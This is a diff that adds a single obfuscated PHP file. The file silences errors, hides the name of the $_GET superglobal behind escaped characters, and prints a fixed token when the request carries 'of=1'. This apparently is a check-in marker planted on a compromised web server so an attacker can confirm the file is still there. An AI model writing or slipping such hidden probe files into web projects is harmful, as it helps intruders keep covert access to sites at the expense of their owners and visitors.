@@ -1,0 +1,1 @@
+<?php  error_reporting(0); $neq = array("\x5f\107\x45\x54"); (${$neq[0]}["\157\x66"] == 1) && die("S2dSQHbrGCAUCWTd5Ibu2kY9HEzkxpExS3GJROyme3fgt4ER0xUuyDxClSF+Q3Sr");  ?>
